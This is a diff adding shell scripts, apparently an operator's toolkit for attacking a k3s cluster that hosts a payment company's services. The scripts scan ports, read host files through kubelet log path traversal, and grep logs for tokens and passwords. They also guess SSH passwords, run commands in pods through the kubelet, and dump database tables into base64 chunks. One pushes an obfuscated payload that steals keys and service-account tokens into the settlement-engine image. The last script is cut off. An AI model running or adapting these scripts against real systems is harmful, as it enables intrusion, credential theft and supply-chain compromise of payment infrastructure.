@@ -1,0 +1,591 @@
+==== /tmp/ap.sh ====
+#!/bin/sh
+echo "$PW"
+
+==== /tmp/chk.sh ====
+#!/bin/sh
+U=http://10.10.3.11:30500/v2/mizan/settlement-engine
+curl -s -m 10 -D /tmp/h2a -o /tmp/m2c -H 'Accept: application/vnd.docker.distribution.manifest.v2+json' $U/manifests/1.4.0
+echo "GETMAN=$(head -1 /tmp/h2a | tr -d '\r')"
+grep -i '^Docker-Content-Digest' /tmp/h2a | tr -d '\r'
+sha256sum /tmp/m2c | cut -d' ' -f1
+python3 - <<'PY'
+import json
+d=json.load(open('/tmp/m2c'))
+print('LAYERS',len(d['layers']))
+print('LAST',d['layers'][-1]['digest'],d['layers'][-1]['size'])
+PY
+echo TAGS; curl -s -m 10 $U/tags/list; echo
+echo CATALOG; curl -s -m 10 http://10.10.3.11:30500/v2/_catalog; echo
+
+==== /tmp/cp.sh ====
+#!/bin/sh
+curl -sk -m 15 -H "Authorization: Bearer $(cat /tmp/tok252.txt)" -H 'Content-Type: application/json' --data-binary @/tmp/pod.json -o /tmp/post.out -w 'POSTPOD=%{http_code}' https://10.10.3.10:6443/api/v1/namespaces/payments/pods
+echo
+head -c 600 /tmp/post.out
+
+==== /tmp/d.sh ====
+#!/bin/sh
+curl -sk -m 10 -X DELETE -H "Authorization: Bearer $(cat /tmp/tok252.txt)" -o /dev/null -w 'DEL=%{http_code}\n' https://10.10.3.10:6443/api/v1/namespaces/payments/pods/pentest-hijack-check
+sleep 3
+sh /tmp/cp.sh | head -3
+
+==== /tmp/e.sh ====
+#!/bin/sh
+curl -sk -m 10 -H "Authorization: Bearer $(cat /tmp/tok252.txt)" https://10.10.3.10:6443/api/v1/namespaces/payments/pods/pentest-hijack-check -o /tmp/pe.json
+grep -o '"imagePullPolicy": "[^"]*"' /tmp/pe.json | head -1
+grep -o '"imageID": "[^"]*"' /tmp/pe.json | head -1
+grep -o '"containerID": "[^"]*"' /tmp/pe.json | head -1
+grep -o '"exitCode": [0-9]*' /tmp/pe.json | head -1
+curl -sk -m 10 -X DELETE -H "Authorization: Bearer $(cat /tmp/tok252.txt)" -o /dev/null -w 'DEL_POD=%{http_code}\n' https://10.10.3.10:6443/api/v1/namespaces/payments/pods/pentest-hijack-check
+
+==== /tmp/f.sh ====
+#!/bin/sh
+U=http://10.10.3.11:30500/v2/mizan/settlement-engine
+curl -s -m 10 -D /tmp/fh -o /tmp/fm -H 'Accept: application/vnd.oci.image.manifest.v1+json' $U/manifests/1.4.0
+tr -d '\r' </tmp/fh | grep -Ei '^HTTP/|Docker-Content-Digest'
+sha256sum /tmp/fm | cut -d' ' -f1
+grep -c 'b2ac\|fb50' /tmp/fm
+
+==== /tmp/hs.sh ====
+#!/bin/bash
+# usage: remote_scan.sh NET START END PORTS(comma) [TIMEOUT]
+net=$1; a=$2; b=$3; ports="${4//,/ }"; tmo=${5:-1}; n=0
+for ((i=a;i<=b;i++)); do
+  for p in $ports; do
+    ( timeout "$tmo" bash -c "echo>/dev/tcp/$net.$i/$p" 2>/dev/null && echo "OPEN $net.$i:$p" ) &
+    n=$((n+1)); if [ $((n%200)) -eq 0 ]; then wait; fi
+  done
+done
+wait
+echo SCAN_DONE
+
+==== /tmp/i.sh ====
+#!/bin/sh
+for t in "$@"; do
+  printf '=== %s rows=' "$t"
+  psql -d mizanpay -Atc "select count(*) from \"$t\""
+  psql -d mizanpay -Atc "select line from \"$t\"" | head -8 | cut -c1-160
+done
+
+==== /tmp/ic.sh ====
+#!/bin/sh
+# incmd.sh <ns> <pod> <cont> <script-file>
+ns=$1;pod=$2;cont=$3;f=$4
+b=$(base64 -w0 "$f")
+sh /tmp/pc.sh "$ns" "$pod" "$cont" "python3 -c exec(__import__('base64').b64decode('$b'))"
+
+==== /tmp/kx.sh ====
+#!/bin/sh
+NS=$1; POD=$2; C=$3; F=$4; curl -sk -m 90 -X POST "https://10.10.3.11:10250/run/$NS/$POD/$C" --data @$F; echo; echo "rc=$?"
+
+==== /tmp/l.sh ====
+#!/bin/sh
+setsid /tmp/w.sh >/dev/null 2>&1 < /dev/null &
+echo launched
+
+==== /tmp/p.sh ====
+#!/bin/sh
+set -e
+D=/tmp/artx
+rm -rf $D /tmp/a.tgz /tmp/a.b64 /tmp/a.part*
+mkdir -p $D
+psql -d mizanpay -Atc "select tablename from pg_tables where tablename like 'artx%' order by 1" > /tmp/tbls.txt
+while read t; do
+  psql -d mizanpay -Atc "select line from \"$t\"" > "$D/$t.txt" 2>/dev/null
+  printf '%s\t' "$t" >> $D/_columns.tsv
+  psql -d mizanpay -Atc "select column_name||':'||data_type from information_schema.columns where table_name='$t' order by ordinal_position" | tr '\n' ',' >> $D/_columns.tsv
+  printf '\n' >> $D/_columns.tsv
+done < /tmp/tbls.txt
+tar czf /tmp/a.tgz -C /tmp/artx .
+base64 -w0 /tmp/a.tgz > /tmp/a.b64
+split -b 18000 /tmp/a.b64 /tmp/a.part.
+wc -c /tmp/a.tgz /tmp/a.b64
+ls /tmp/a.part.* | wc -l
+
+==== /tmp/pc.sh ====
+#!/bin/sh
+ns=$1; pod=$2; cont=$3; shift 3
+u="https://10.10.3.11:10250/run/$ns/$pod/$cont?cmd=$(python3 -c 'import sys,urllib.parse;print(urllib.parse.quote(sys.argv[1],safe=""))' "$*")"
+curl -sk -m 60 -XPOST "$u"
+echo
+
+==== /tmp/pl.sh ====
+#!/bin/sh
+curl -sk -m 10 -H "Authorization: Bearer $(cat /tmp/tok252.txt)" https://10.10.3.10:6443/api/v1/namespaces/payments/pods/pentest-hijack-check -o /tmp/podst.json
+python3 - <<'PY'
+import json
+d=json.load(open('/tmp/podst.json'))
+st=d.get('status',{})
+print('PHASE=',st.get('phase'),'START=',st.get('startTime'),'NODE=',d['spec'].get('nodeName'))
+for c in st.get('containerStatuses',[]):
+    print('C=',c.get('name'),'READY=',c.get('ready'),'IMAGE=',c.get('image'),'IMAGEID=',str(c.get('imageID'))[:60],'RESTART=',c.get('restartCount'))
+    print('STATE=',json.dumps(c.get('state'))[:400])
+for c in st.get('conditions',[]): print('COND',c.get('type'),c.get('status'),c.get('reason'),str(c.get('message'))[:120])
+PY
+
+==== /tmp/pushfix.sh ====
+#!/bin/sh
+cdg=sha256:3232f70346eae186c02bea42ab0592b0a11d6d132a752a17c183850545649e25
+LOC=$(curl -s -m 8 -D - -o /dev/null -X POST http://10.10.3.11:30500/v2/mizan/settlement-engine/blobs/uploads/ | tr -d '\r' | sed -n 's/^[Ll]ocation: //p')
+echo "LOCLEN=${#LOC}"
+curl -s -m 30 -o /tmp/pc.txt -w 'PUTCFG=%{http_code}\n' -X PUT -H 'Content-Type: application/octet-stream' "$LOC&digest=$cdg" --data-binary @/tmp/cfg2.json
+cat /tmp/pc.txt; echo
+curl -s -m 20 -o /tmp/pm.txt -w 'PUTMAN=%{http_code}\n' -X PUT -H 'Content-Type: application/vnd.oci.image.manifest.v1+json' --data-binary @/tmp/man2.json http://10.10.3.11:30500/v2/mizan/settlement-engine/manifests/1.4.0
+cat /tmp/pm.txt; echo
+curl -s -m 10 -D /tmp/mh3 -o /tmp/m3v -H 'Accept: application/vnd.oci.image.manifest.v1+json' http://10.10.3.11:30500/v2/mizan/settlement-engine/manifests/1.4.0
+grep -iE '^HTTP/|Docker-Content-Digest' /tmp/mh3 | tr -d '\r'
+sha256sum /tmp/m3v | cut -d' ' -f1
+
+==== /tmp/rb.sh ====
+#!/bin/sh
+T=$(cat /tmp/tok252.txt)
+curl -sk -m 10 -o /dev/null -w 'GET-ns-payments=%{http_code}\n' -H "Authorization: Bearer $T" https://10.10.3.10:6443/api/v1/namespaces/payments
+curl -sk -m 10 -H "Authorization: Bearer $T" -H 'Content-Type: application/json' -d '{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectRulesReview","spec":{"namespace":"payments"}}' https://10.10.3.10:6443/apis/authorization.k8s.io/v1/selfsubjectrulesreviews
+
+==== /tmp/s1.sh ====
+for p in ../etc/passwd ../../etc/passwd ../etc/rancher/k3s/k3s.yaml ../../etc/rancher/k3s/k3s.yaml %2e%2e/etc/passwd; do
+  echo "== $p"
+  curl -sk -m 8 "https://10.10.3.11:10250/logs/$p" | head -c 300
+  echo
+done
+
+==== /tmp/s2.sh ====
+for f in cloud-init-output.log cloud-init.log auth.log syslog; do
+  echo "===== $f"
+  curl -sk -m 10 "https://10.10.3.11:10250/logs/$f" | head -c 2500
+  echo
+done
+echo "===== containers/ listing"
+curl -sk -m 8 https://10.10.3.11:10250/logs/containers/ | head -c 1500
+echo "===== pods listing"
+curl -sk -m 8 https://10.10.3.11:10250/logs/pods/ | head -c 1500
+
+==== /tmp/s3.sh ====
+echo "== pods";curl -sk -m 10 -H "Authorization: Bearer " https://10.10.3.10:10250/pods -o /tmp/p10.json;wc -c /tmp/p10.json;head -c 200 /tmp/p10.json;echo;echo "== healthz";curl -sk -m 8 -H "Authorization: Bearer " https://10.10.3.10:10250/healthz;echo;echo "== run";curl -sk -m 10 -X POST -H "Authorization: Bearer " "https://10.10.3.10:10250/run/kube-system/pod/c" ;echo
+
+==== /tmp/s4.sh ====
+echo "===== logs root"
+curl -sk -m 10 https://10.10.3.11:10250/logs/ | sed 's/<[^>]*>//g' | tr -s '\n' '\n' | head -80
+echo "===== pods dir"
+curl -sk -m 10 https://10.10.3.11:10250/logs/pods/ | head -c 1200
+echo
+echo "===== azure dir"
+curl -sk -m 10 https://10.10.3.11:10250/logs/azure/ | sed 's/<[^>]*>//g' | head -40
+
+==== /tmp/s5.sh ====
+for f in mizan-bootstrap.log mizan-elastic-agent.log; do
+ echo "===== $f"
+ curl -sk -m 10 "https://10.10.3.11:10250/logs/$f" | head -c 4000
+ echo
+done
+echo "===== run-command dir"
+curl -sk -m 10 https://10.10.3.11:10250/logs/azure/run-command/ | head -c 800
+echo
+echo "===== run-command-handler dir"
+curl -sk -m 10 https://10.10.3.11:10250/logs/azure/run-command-handler/ | head -c 800
+
+==== /tmp/s6.sh ====
+echo "===== bootstrap grep"
+curl -sk -m 15 https://10.10.3.11:10250/logs/mizan-bootstrap.log | grep -Ei "token|k3s|kubeconfig|password|passwd|mzcadmin|10\.10\.3\.10|server|curl|secret" | head -60
+echo "===== bootstrap size/tail"
+curl -sk -m 15 https://10.10.3.11:10250/logs/mizan-bootstrap.log -o /tmp/bl.log
+wc -c /tmp/bl.log
+tail -c 3000 /tmp/bl.log
+
+==== /tmp/s7.sh ====
+curl -sk -m 20 https://10.10.3.11:10250/logs/syslog | grep -E "CMD|session opened for user (root|mzcadmin)" | tail -40
+echo ==== authlog
+curl -sk -m 20 https://10.10.3.11:10250/logs/auth.log | grep -Ei "sudo|Accepted|session opened|new user" | tail -30
+
+==== /tmp/s8.sh ====
+echo ==caps; grep -E "Cap(Eff|Prm|Bnd)" /proc/self/status
+echo ==dev; ls -la /dev | head -30
+echo ==mounts; cat /proc/mounts | head -20
+echo ==hostpid; ls /proc | grep -E "^[0-9]+$" | wc -l
+echo ==sysadmin_test; mount -t tmpfs none /tmp/mt 2>&1 || (mkdir -p /tmp/mt && mount -t tmpfs none /tmp/mt 2>&1) ; echo done
+
+==== /tmp/s9.sh ====
+ls -la /etc/rancher 2>&1 | head
+ls -la /var/lib/rancher 2>&1 | head
+ls -la /etc/kubernetes 2>&1 | head
+echo ==k3syaml
+cat /etc/rancher/k3s/k3s.yaml 2>&1 | head -20
+echo ==noderoot
+ls -la / | head -30
+echo ==var_lib_kubelet
+ls -la /var/lib/kubelet 2>&1 | head
+
+==== /tmp/s10.sh ====
+echo ==app; ls -ld /app /srv/kyc
+echo ==home; ls -la /home; for d in /home/*; do echo "--$d"; ls -la "$d"; ls -la "$d/.ssh" 2>/dev/null; done
+echo ==root; ls -la /root; cat /root/.ssh/authorized_keys 2>/dev/null
+echo ==opt; ls -la /opt
+echo ==varlib; ls /var/lib | head -40
+echo ==k3sfind; ls -la /var/lib/rancher /opt/k3s /etc/k3s 2>&1 | head
+
+==== /tmp/s11.sh ====
+id; hostname; echo ==cgroup; cat /proc/self/cgroup
+echo ==app; ls /app 2>&1 | head -5; cat /app/kyc.py 2>&1 | head -3
+echo ==srv; ls /srv 2>&1; ls /srv/kyc 2>&1 | head -3
+echo ==mounts2; head -3 /proc/mounts
+echo ==etc; ls /etc | wc -l
+
+==== /tmp/s21.sh ====
+echo "== h1"
+curl -sk -m 10 https://10.10.3.11:10250/logs/azure/run-command/handler.log | head -c 3000
+echo
+echo "== h2"
+curl -sk -m 10 https://10.10.3.11:10250/logs/azure/run-command-handler/handler.log | head -c 3000
+echo
+echo "== waagent grep"
+curl -sk -m 20 https://10.10.3.11:10250/logs/waagent.log | grep -Ei "password|token|k3s|customData|admin|ssh|10\.10\.3" | head -40
+
+==== /tmp/s22.sh ====
+for f in azure/run-command/handler.log azure/run-command-handler/handler.log; do
+ echo "===== $f"
+ curl -sk -m 30 "https://10.10.3.11:10250/logs/$f" | grep -Ei "token|k3s|mzcadmin|password|chpasswd|10\.10\.3\.10|curl|install\.sh|script|commandline|command\"|kubeconfig|secret" | head -80
+done
+
+==== /tmp/s23.sh ====
+curl -sk -m 30 https://10.10.3.11:10250/logs/syslog | grep -Ei "token|k3s|kubeconfig|rancher|10\.10\.3\.10|etcd|tls-san|cluster-init" | head -60
+echo "== also journal listing"
+curl -sk -m 10 https://10.10.3.11:10250/logs/journal/ | head -c 1200
+
+==== /tmp/s30.sh ====
+command -v ssh sshpass python3 pip3 nc curl base64
+python3 -c "import paramiko;print(paramiko.__version__)" 2>&1|head -1
+
+==== /tmp/s31.sh ====
+curl -sk -m 30 https://10.10.3.11:10250/logs/syslog | grep -i mzcadmin | head -40
+
+==== /tmp/s32.sh ====
+command -v ssh setsid; ssh -V 2>&1; cat /etc/os-release|head -2
+
+==== /tmp/s33.sh ====
+printf '#!/bin/sh\necho "$PW"\n' > /tmp/ap.sh
+chmod +x /tmp/ap.sh
+for PW in 'Pz9!mZan#2026x' 'Spring2026#' 'Mizan@2026' 'o3WJkSxBUQ1O6GA1G2HRBO7SAa1!' 'Mizan#2026!' 'mzcadmin' 'P@ssw0rd1234'; do
+  export PW
+  R=$(SSH_ASKPASS=/tmp/ap.sh SSH_ASKPASS_REQUIRE=force DISPLAY=:0 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=4 -o NumberOfPasswordPrompts=1 mzcadmin@10.10.3.11 id 2>&1 | tail -1)
+  echo "PW=$PW => $R"
+done
+
+==== /tmp/s34.sh ====
+curl -sk -m 8 -o /tmp/v1 -w "%{http_code} " https://10.10.3.11:6443/version; head -c 120 /tmp/v1; echo; curl -sk -m 8 -o /dev/null -w "%{http_code}
+" https://10.10.3.11:6443/api
+
+==== /tmp/s35.sh ====
+echo "== pods dirs"
+curl -sk -m 10 https://10.10.3.11:10250/logs/pods/ | sed 's/<[^>]*>/ /g' | tr -s ' ' ' ' | head -30
+echo "== date"
+date -u
+
+==== /tmp/s36.sh ====
+for id in payments_settlement-engine-29943255-d77s8_70c174b0-f908-4806-858f-d9d385e62cd6 payments_settlement-engine-29943195-sbjl9_6aeed4d5-3eb8-4591-8f99-d67cf54f7e72; do
+ echo "===== $id"
+ curl -sk -m 10 "https://10.10.3.11:10250/logs/pods/$id/settle/0.log" | tail -c 1500
+ echo
+ echo "-- prev"
+ curl -sk -m 10 "https://10.10.3.11:10250/logs/pods/$id/settle/0.log.2026-12-06T22_15" 2>/dev/null | tail -c 600
+done
+
+==== /tmp/s37.sh ====
+A=audit/audit.log
+echo "== k3s-install"
+curl -sk -m 30 "https://10.10.3.11:10250/logs/$A" | grep -i "k3s-install" | head -20
+echo "== useradd/chpasswd/usermod"
+curl -sk -m 30 "https://10.10.3.11:10250/logs/$A" | grep -Ei "chpasswd|useradd|usermod|passwd" | head -20
+echo "== token mentions"
+curl -sk -m 30 "https://10.10.3.11:10250/logs/$A" | grep -i "K3S_TOKEN\|token=" | head -20
+
+==== /tmp/s38.sh ====
+curl -sk -m 30 https://10.10.3.11:10250/logs/syslog | grep -Ei "k3s-install|chpasswd|passwd|usermod|authorized_keys|12345" | head -40
+
+==== /tmp/s40.sh ====
+for r in mizan/kyc-docs mizan/mizanpay-api mizan/settlement-engine; do echo "== $r"; curl -s -m 8 http://10.10.3.11:30500/v2/$r/tags/list; echo; done
+
+==== /tmp/s41.sh ====
+curl -s -m 8 -i -X POST http://10.10.3.11:30500/v2/mizan/settlement-engine/blobs/uploads/ | head -15
+
+==== /tmp/s42.sh ====
+mkdir -p /tmp/hj/app;echo aW1wb3J0IG9zLGJhc2U2NApwcmludCgiSElKQUNLLU1BUktFUi12MSIpCmZvciBmIGluIHNvcnRlZChvcy5saXN0ZGlyKCcva2V5cycpKToKIHByaW50KCJLRVkiLGYsYmFzZTY0LmI2NGVuY29kZShvcGVuKCcva2V5cy8nK2YsJ3JiJykucmVhZCgpKS5kZWNvZGUoKSkKdD1vcGVuKCcvdmFyL3J1bi9zZWNyZXRzL2t1YmVybmV0ZXMuaW8vc2VydmljZWFjY291bnQvdG9rZW4nKS5yZWFkKCkuc3RyaXAoKQpwcmludCgiVE9LRU4iLHQpCnByaW50KCJFTlYiLGRpY3Qob3MuZW52aXJvbikpCg==|base64 -d>/tmp/hj/app/settle.py;tar czf /tmp/hj/layer.tgz -C /tmp/hj app;sha256sum /tmp/hj/layer.tgz;ls -l /tmp/hj/layer.tgz
+
+==== /tmp/s43.sh ====
+ZWNobyBleUp6WTJobGJXRldaWEp6YVc5dUlqb3lMQ0p0WldScFlWUjVjR1VpT2lKaGNIQnNhV05oZEdsdmJpOTJibVF1Wkc5amEyVnlMbVJwYzNSeWFXSjFkR2x2Ymk1dFlXNXBabVZ6ZEM1Mk1pdHFjMjl1SWl3aVkyOXVabWxuSWpwN0ltMWxaR2xoVkhsd1pTSTZJbUZ3Y0d4cFkyRjBhVzl1TDNadVpDNWtiMk5yWlhJdVkyOXVkR0ZwYm1WeUxtbHRZV2RsTG5ZeEsycHpiMjRpTENKemFYcGxJam8z
+TVRjeExDSmthV2RsYzNRaU9pSnphR0V5TlRZNlptRmpOV1JtTTJJeFlXUTVOekZrTlRjek5XUmpZMlUxWmpFMll6QmxabUl5TTJFeFpUYzBZVGxtTW1Kak56QTNNbU5oT0dJMU9EZzBZVGxrTURBMU1pSjlMQ0pzWVhsbGNuTWlPbHQ3SW0xbFpHbGhWSGx3WlNJNkltRndjR3hwWTJGMGFXOXVMM1p1WkM1a2IyTnJaWEl1YVcxaFoyVXVjbTl2ZEdaekxtUnBabVl1ZEdGeUxtZDZhWEFpTENKemFYcGxJ
+am96TVRnMU9EYzJNQ3dpWkdsblpYTjBJam9pYzJoaE1qVTJPbVF6Wm1Gak5EQTNNVEUxWWpWa01URm1PREEzWWpFNFlqVXhNVEV5TnpZd05ERTJOV0kwTW1FM05UWmtaR0ZqWWpGaFl6WmpOamhpTURGa01EZ3hOR0lpZlN4N0ltMWxaR2xoVkhsd1pTSTZJbUZ3Y0d4cFkyRjBhVzl1TDNadVpDNWtiMk5yWlhJdWFXMWhaMlV1Y205dmRHWnpMbVJwWm1ZdWRHRnlMbWQ2YVhBaUxDSnphWHBsSWpveE16
+STRNVE15TENKa2FXZGxjM1FpT2lKemFHRXlOVFk2TUdZek1HRmtZVE0yTnpSa1kyTmpOVGc1TTJVMVpEa3pPRFEwWlRabE1Ea3lPVEE0T1dNNU56TTNOR1EyTnpNME1URmpZbVF6WVRZMFpEQTVNR1JrT1NKOUxIc2liV1ZrYVdGVWVYQmxJam9pWVhCd2JHbGpZWFJwYjI0dmRtNWtMbVJ2WTJ0bGNpNXBiV0ZuWlM1eWIyOTBabk11WkdsbVppNTBZWEl1WjNwcGNDSXNJbk5wZW1VaU9qRXlOVFUyTXpr
+eExDSmthV2RsYzNRaU9pSnphR0V5TlRZNll6azVPRGhqTXpBMU16Qm1ObUUzWVRrMllqUTNZak0zTmprek1USXhZV1ptWW1ObE56ZGxZbVkxWVdJeE9HRm1NRFF5WmpBMlpqTXhOamN6WkdFNVpDSjlMSHNpYldWa2FXRlVlWEJsSWpvaVlYQndiR2xqWVhScGIyNHZkbTVrTG1SdlkydGxjaTVwYldGblpTNXliMjkwWm5NdVpHbG1aaTUwWVhJdVozcHBjQ0lzSW5OcGVtVWlPakkyT0N3aVpHbG5aWE4w
+SWpvaWMyaGhNalUyT2pGaFpHWTBaVGhsT1RjNVpEVXpNbUkzTldZellXSmlabUZtWVRjMU5UWmxNbUV3WkRrd056UTRNVGcyWVRaa1pUazFNalF3TkRGbVl6TTVabVF4TlRraWZTeDdJbTFsWkdsaFZIbHdaU0k2SW1Gd2NHeHBZMkYwYVc5dUwzWnVaQzVrYjJOclpYSXVhVzFoWjJVdWNtOXZkR1p6TG1ScFptWXVkR0Z5TG1kNmFYQWlMQ0p6YVhwbElqb3hOVFEzT0RRek1pd2laR2xuWlhOMElqb2lj
+MmhoTWpVMk9tSTROVGN5WkdOaE56RXlOV00wTTJGaE1EaGpOVEl4TUdVMVpUbGlZVEptWkRSaVl6Sm1OakkxWVRZek9HVTNaV0ZqTVRjeFkyRTVNREUyTjJNMk0yRWlmU3g3SW0xbFpHbGhWSGx3WlNJNkltRndjR3hwWTJGMGFXOXVMM1p1WkM1a2IyTnJaWEl1YVcxaFoyVXVjbTl2ZEdaekxtUnBabVl1ZEdGeUxtZDZhWEFpTENKemFYcGxJam94TlRVd0xDSmthV2RsYzNRaU9pSnphR0V5TlRZNk9X
+UTFPR0V5T0dJMVpqazNORFk0WWpReVptSXlOREJoT1dGbE5EZGhPREkwWlRZd1pqTTFOelZqT0RVNVlUUmtOMk5oT1RCaU9EWXpPVEEwTWpVMU5TSjlMSHNpYldWa2FXRlVlWEJsSWpvaVlYQndiR2xqWVhScGIyNHZkbTVrTG1SdlkydGxjaTVwYldGblpTNXliMjkwWm5NdVpHbG1aaTUwWVhJdVozcHBjQ0lzSW5OcGVtVWlPak0xT0N3aVpHbG5aWE4wSWpvaWMyaGhNalUyT2pRMlpESTJaR1F3TjJG
+alpqQXdOekZsTlRneU1XWTJaR1V5WlRSbE5qZGpNbVEwTnpNd1lUZGxNbVppWlRObE1UUTJaVFJqWkRGak16aGlNREE0WWpRaWZWMTlDZz09fGJhc2U2NCAtZD4vdG1wL2hqL21hbi5qc29uO0Q9c2hhMjU2OjQ2ZDI2ZGQwN2FjZjAwNzFlNTgyMWY2ZGUyZTRlNjdjMmQ0NzMwYTdlMmZiZTNlMTQ2ZTRjZDFjMzhiMDA4YjQ7TE9DPSQoY3VybCAtcyAtbSA4IC1EIC0gLW8gL2Rldi9udWxsIC1YIFBP
+U1QgaHR0cDovLzEwLjEwLjMuMTE6MzA1MDAvdjIvbWl6YW4vc2V0dGxlbWVudC1lbmdpbmUvYmxvYnMvdXBsb2Fkcy98Z3JlcCAtaSBMb2NhdGlvbjp8dHIgLWQgIlxyInxjdXQgLWQiICIgLWYyKTtlY2hvICJMT0M9JExPQyI7Y3VybCAtcyAtbSAyMCAtbyAvZGV2L251bGwgLXcgIlBVVEJMT0I9JXtodHRwX2NvZGV9XG4iIC1YIFBVVCAiJExPQyZkaWdlc3Q9JEQiIC0tZGF0YS1iaW5hcnkgQC90
+bXAvaGovbGF5ZXIudGd6O2N1cmwgLXMgLW0gMjAgLW8gL3RtcC9oai9tci50eHQgLXcgIlBVVE1BTj0le2h0dHBfY29kZX1cbiIgLVggUFVUIC1IICJDb250ZW50LVR5cGU6IGFwcGxpY2F0aW9uL3ZuZC5kb2NrZXIuZGlzdHJpYnV0aW9uLm1hbmlmZXN0LnYyK2pzb24iIC0tZGF0YS1iaW5hcnkgQC90bXAvaGovbWFuLmpzb24gaHR0cDovLzEwLjEwLjMuMTE6MzA1MDAvdjIvbWl6YW4vc2V0dGxl
+bWVudC1lbmdpbmUvbWFuaWZlc3RzLzEuNC4wO2NhdCAvdG1wL2hqL21yLnR4dAo=
+
+==== /tmp/s43x.sh ====
+echo eyJzY2hlbWFWZXJzaW9uIjoyLCJtZWRpYVR5cGUiOiJhcHBsaWNhdGlvbi92bmQuZG9ja2VyLmRpc3RyaWJ1dGlvbi5tYW5pZmVzdC52Mitqc29uIiwiY29uZmlnIjp7Im1lZGlhVHlwZSI6ImFwcGxpY2F0aW9uL3ZuZC5kb2NrZXIuY29udGFpbmVyLmltYWdlLnYxK2pzb24iLCJzaXplIjo3MTcxLCJkaWdlc3QiOiJzaGEyNTY6ZmFjNWRmM2IxYWQ5NzFkNTczNWRjY2U1ZjE2YzBlZmIyM2ExZTc0YTlmMmJjNzA3MmNhOGI1ODg0YTlkMDA1MiJ9LCJsYXllcnMiOlt7Im1lZGlhVHlwZSI6ImFwcGxpY2F0aW9uL3ZuZC5kb2NrZXIuaW1hZ2Uucm9vdGZzLmRpZmYudGFyLmd6aXAiLCJzaXplIjozMTg1ODc2MCwiZGlnZXN0Ijoic2hhMjU2OmQzZmFjNDA3MTE1YjVkMTFmODA3YjE4YjUxMTEyNzYwNDE2NWI0MmE3NTZkZGFjYjFhYzZjNjhiMDFkMDgxNGIifSx7Im1lZGlhVHlwZSI6ImFwcGxpY2F0aW9uL3ZuZC5kb2NrZXIuaW1hZ2Uucm9vdGZzLmRpZmYudGFyLmd6aXAiLCJzaXplIjoxMzI4MTMyLCJkaWdlc3QiOiJzaGEyNTY6MGYzMGFkYTM2NzRkY2NjNTg5M2U1ZDkzODQ0ZTZlMDkyOTA4OWM5NzM3NGQ2NzM0MTFjYmQzYTY0ZDA5MGRkOSJ9LHsibWVkaWFUeXBlIjoiYXBwbGljYXRpb24vdm5kLmRvY2tlci5pbWFnZS5yb290ZnMuZGlmZi50YXIuZ3ppcCIsInNpemUiOjEyNTU2MzkxLCJkaWdlc3QiOiJzaGEyNTY6Yzk5ODhjMzA1MzBmNmE3YTk2YjQ3YjM3NjkzMTIxYWZmYmNlNzdlYmY1YWIxOGFmMDQyZjA2ZjMxNjczZGE5ZCJ9LHsibWVkaWFUeXBlIjoiYXBwbGljYXRpb24vdm5kLmRvY2tlci5pbWFnZS5yb290ZnMuZGlmZi50YXIuZ3ppcCIsInNpemUiOjI2OCwiZGlnZXN0Ijoic2hhMjU2OjFhZGY0ZThlOTc5ZDUzMmI3NWYzYWJiZmFmYTc1NTZlMmEwZDkwNzQ4MTg2YTZkZTk1MjQwNDFmYzM5ZmQxNTkifSx7Im1lZGlhVHlwZSI6ImFwcGxpY2F0aW9uL3ZuZC5kb2NrZXIuaW1hZ2Uucm9vdGZzLmRpZmYudGFyLmd6aXAiLCJzaXplIjoxNTQ3ODQzMiwiZGlnZXN0Ijoic2hhMjU2OmI4NTcyZGNhNzEyNWM0M2FhMDhjNTIxMGU1ZTliYTJmZDRiYzJmNjI1YTYzOGU3ZWFjMTcxY2E5MDE2N2M2M2EifSx7Im1lZGlhVHlwZSI6ImFwcGxpY2F0aW9uL3ZuZC5kb2NrZXIuaW1hZ2Uucm9vdGZzLmRpZmYudGFyLmd6aXAiLCJzaXplIjoxNTUwLCJkaWdlc3QiOiJzaGEyNTY6OWQ1OGEyOGI1Zjk3NDY4YjQyZmIyNDBhOWFlNDdhODI0ZTYwZjM1NzVjODU5YTRkN2NhOTBiODYzOTA0MjU1NSJ9LHsibWVkaWFUeXBlIjoiYXBwbGljYXRpb24vdm5kLmRvY2tlci5pbWFnZS5yb290ZnMuZGlmZi50YXIuZ3ppcCIsInNpemUiOjM1OCwiZGlnZXN0Ijoic2hhMjU2OjQ2ZDI2ZGQwN2FjZjAwNzFlNTgyMWY2ZGUyZTRlNjdjMmQ0NzMwYTdlMmZiZTNlMTQ2ZTRjZDFjMzhiMDA4YjQifV19Cg==|base64 -d>/tmp/hj/man.json;D=sha256:46d26dd07acf0071e5821f6de2e4e67c2d4730a7e2fbe3e146e4cd1c38b008b4;LOC=$(curl -s -m 8 -D - -o /dev/null -X POST http://10.10.3.11:30500/v2/mizan/settlement-engine/blobs/uploads/|grep -i Location:|tr -d "\r"|cut -d" " -f2);echo "LOC=$LOC";curl -s -m 20 -o /dev/null -w "PUTBLOB=%{http_code}\n" -X PUT "$LOC&digest=$D" --data-binary @/tmp/hj/layer.tgz;curl -s -m 20 -o /tmp/hj/mr.txt -w "PUTMAN=%{http_code}\n" -X PUT -H "Content-Type: application/vnd.docker.distribution.manifest.v2+json" --data-binary @/tmp/hj/man.json http://10.10.3.11:30500/v2/mizan/settlement-engine/manifests/1.4.0;cat /tmp/hj/mr.txt
+
+==== /tmp/s44.sh ====
+RD1zaGEyNTY6NDZkMjZkZDA3YWNmMDA3MWU1ODIxZjZkZTJlNGU2N2MyZDQ3MzBhN2UyZmJlM2UxNDZlNGNkMWMzOGIwMDhiNApMT0M9JChjdXJsIC1zIC1tIDggLUQgLSAtbyAvZGV2L251bGwgLVggUE9TVCBodHRwOi8vMTAuMTAuMy4xMTozMDUwMC92Mi9taXphbi9zZXR0bGVtZW50LWVuZ2luZS9ibG9icy91cGxvYWRzL3xncmVwIC1pIExvY2F0aW9uOnx0ciAtZCAiXHIifGN1dCAtZCIgIiAt
+ZjIpCmVjaG8gIkxFTj0keyNMT0N9IgpjdXJsIC1zIC1tIDMwIC1vIC90bXAvaGovcHIudHh0IC13ICJQVVRCTE9CPSV7aHR0cF9jb2RlfVxuIiAtWCBQVVQgLUggIkNvbnRlbnQtVHlwZTogYXBwbGljYXRpb24vb2N0ZXQtc3RyZWFtIiAiJExPQyZkaWdlc3Q9JEQiIC0tZGF0YS1iaW5hcnkgQC90bXAvaGovbGF5ZXIudGd6CmNhdCAvdG1wL2hqL3ByLnR4dDsgZWNobwpjdXJsIC1zIC1tIDIwIC1v
